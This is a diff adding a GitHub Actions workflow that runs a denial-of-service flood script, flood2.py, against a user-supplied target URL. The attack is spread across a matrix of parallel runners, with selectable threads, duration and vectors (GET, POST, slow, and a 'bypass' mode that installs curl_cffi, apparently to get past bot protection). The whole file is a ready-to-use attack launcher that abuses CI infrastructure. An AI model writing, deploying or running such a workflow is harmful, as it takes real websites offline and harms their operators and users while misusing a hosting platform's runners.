@@ -1,0 +1,41 @@
+name: Factory
+
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        description: "URL цели"
+        required: true
+      vector:
+        description: "get | post | slow | bypass"
+        default: "get"
+      matrix:
+        description: "JSON-массив раннеров, напр. [1,2,3,4,5]"
+        required: true
+      threads:
+        description: "потоков на раннер"
+        default: "100"
+      minutes:
+        description: "длительность в минутах"
+        default: "14"
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    continue-on-error: true
+    strategy:
+      fail-fast: false
+      matrix:
+        n: ${{ fromJson(github.event.inputs.matrix) }}
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup vector
+        run: |
+          if [ "${{ github.event.inputs.vector }}" = "bypass" ]; then
+            pip install -q curl_cffi
+          fi
+      - name: Attack
+        run: |
+          DUR=$(( ${{ github.event.inputs.minutes }} * 60 ))
+          python3 flood2.py "${{ github.event.inputs.target }}" "${{ github.event.inputs.vector }}" ${{ github.event.inputs.threads }} $DUR
